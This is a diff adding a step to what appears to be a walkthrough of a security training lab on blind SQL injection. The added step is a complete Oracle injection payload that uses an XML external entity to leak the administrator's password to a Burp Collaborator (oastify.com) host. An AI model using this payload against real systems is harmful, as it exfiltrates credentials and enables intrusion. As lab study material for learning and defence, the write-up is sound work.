@@ -99,3 +99,18 @@ and press on copy to clipboard. you will get the link collaborator link. add tha
 
 
 
+****
+
+
+
+
+now it's time for editing the query to get the password of administrator user. query will be as following:
+
+
+
+
+'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.39at9e2to3g09g5xrjqlc6furlxhld92.oastify.com/">+%25remote%3b]>'),'/l')+FROM+dual--
+
+
+- Explain: 
+
